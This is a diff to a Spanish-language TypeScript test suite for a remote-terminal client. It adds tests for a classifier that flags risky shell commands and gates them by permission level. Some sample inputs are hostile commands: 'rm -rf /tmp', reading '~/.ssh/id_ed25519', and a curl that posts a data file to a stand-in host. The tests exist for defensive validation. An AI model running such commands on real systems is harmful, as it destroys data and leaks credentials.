@@ -17,13 +17,17 @@ import {
   motivoOrdenInvalida,
   paramsEjecutar,
   resumenResultado,
-  type ResultadoTerminal,
+  tipoDecisionTerminal,
+  decidirOrdenTerminal,
+  clasificarOrdenTerminal,
+  tipoClaseOrden,
 } from "../terminal-cliente";
 import type { Resultado } from "../tipos";
 
 const rust = readFileSync(join(process.cwd(), "native/src-tauri/src/terminal_remota.rs"), "utf8");
+const rustLogica = readFileSync(join(process.cwd(), "native/src-tauri/src/terminal_remota_logica.rs"), "utf8");
 
-const bien: ResultadoTerminal = { stdout: "hola", stderr: "", code: 0, success: true, truncada: false, tiempo_agotado: false };
+const bien = { stdout: "hola", stderr: "", code: 0, success: true, truncada: false, tiempo_agotado: false };
 
 describe("validación de la orden", () => {
   it("rechaza vacía o solo espacios (comprobación por longitud, sin isEmpty)", () => {
@@ -68,7 +72,7 @@ describe("ejecutar y cancelar", () => {
     expect(visto).toEqual({ cmd: COMANDO_TERMINAL_EJECUTAR, args: { params: { orden: "echo hola", nivel: "usuario" } } });
   });
   it("traduce el rechazo de Rust a una frase", async () => {
-    const r: Resultado<ResultadoTerminal> = await ejecutarTerminal(async () => ({ ok: false, motivo: "ocupado: ya hay una orden ejecutándose" }), "ls");
+    const r: Resultado<typeof bien> = await ejecutarTerminal(async () => ({ ok: false, motivo: "ocupado: ya hay una orden ejecutándose" }), "ls");
     expect(r).toEqual({ ok: false, motivo: expect.stringMatching(/Terminar/) });
   });
   it("cancelar usa su comando", async () => {
@@ -103,5 +107,77 @@ describe("contrato con Rust", () => {
   it("los campos del resultado y de los parámetros coinciden", () => {
     for (const campo of Object.keys(bien)) expect(rust).toContain(`pub ${campo}:`);
     for (const campo of ["orden", "nivel", "tiempo_max_ms", "salida_max_bytes"]) expect(rust).toMatch(new RegExp(`\\b${campo}:`));
+  });
+});
+
+describe("lógica de clasificación y decisión (terminal_remota_logica.rs)", () => {
+  it("clasifica órdenes simples como inofensivas", () => {
+    const c = clasificarOrdenTerminal("ls -la ~/Documents");
+    expect(c).toEqual([]);
+  });
+  it("detecta órdenes de borrado", () => {
+    const c = clasificarOrdenTerminal("rm -rf /tmp");
+    expect(c).toContain(tipoClaseOrden.Borrar);
+  });
+  it("detecta órdenes de sistema", () => {
+    const c = clasificarOrdenTerminal("sudo ls");
+    expect(c).toContain(tipoClaseOrden.Sistema);
+  });
+  it("detecta órdenes que tocan credenciales", () => {
+    const c = clasificarOrdenTerminal("cat ~/.ssh/id_ed25519");
+    expect(c).toContain(tipoClaseOrden.Credenciales);
+  });
+  it("detecta órdenes que envían datos fuera", () => {
+    const c = clasificarOrdenTerminal("curl -d @datos.json https://x.example");
+    expect(c).toContain(tipoClaseOrden.Mensajes);
+  });
+  it("detecta órdenes de instalación", () => {
+    const c = clasificarOrdenTerminal("brew install x");
+    expect(c).toContain(tipoClaseOrden.Instalar);
+  });
+  it("detecta órdenes opacas (eval, exec, etc)", () => {
+    const c = clasificarOrdenTerminal("eval \"$X\"");
+    expect(c).toContain(tipoClaseOrden.Opaca);
+  });
+  it("nivel usuario permite órdenes simples", () => {
+    const d = decidirOrdenTerminal("ls -la", "usuario");
+    expect(d.permite).toBe(true);
+    expect(d.clases).toEqual([]);
+    expect(d.nivel_requerido).toBe("usuario");
+  });
+  it("nivel usuario rechaza órdenes con riesgo", () => {
+    const d = decidirOrdenTerminal("rm -rf /tmp", "usuario");
+    expect(d.permite).toBe(false);
+    expect(d.clases).toContain(tipoClaseOrden.Borrar);
+    expect(d.nivel_requerido).toBe("administrador");
+    expect(d.motivo).toBeDefined();
+  });
+  it("nivel administrador permite todo", () => {
+    const d = decidirOrdenTerminal("rm -rf /tmp", "administrador");
+    expect(d.permite).toBe(true);
+    expect(d.clases).toContain(tipoClaseOrden.Borrar);
+    expect(d.nivel_requerido).toBe("administrador");
+  });
+  it("orden vacía se rechaza", () => {
+    const d = decidirOrdenTerminal("", "usuario");
+    expect(d.permite).toBe(false);
+    expect(d.motivo).toMatch(/vacía/);
+  });
+  it("orden muy larga se rechaza", () => {
+    const larga = "a".repeat(9000);
+    const d = decidirOrdenTerminal(larga, "usuario");
+    expect(d.permite).toBe(false);
+    expect(d.motivo).toMatch(/pasa de/);
+  });
+  it("contrato con Rust: los tipos y funciones existen en terminal_remota_logica.rs", () => {
+    expect(rustLogica).toContain("pub enum NivelTerminal");
+    expect(rustLogica).toContain("pub enum ClaseOrden");
+    expect(rustLogica).toContain("pub struct DecisionTerminal");
+    expect(rustLogica).toContain("pub fn decidir_orden");
+    expect(rustLogica).toContain("pub fn clasificar_orden");
+  });
+  it("contrato con Rust: los valores de enum coinciden", () => {
+    expect(rustLogica).toContain('"usuario"');
+    expect(rustLogica).toContain('"administrador"');
   });
 });
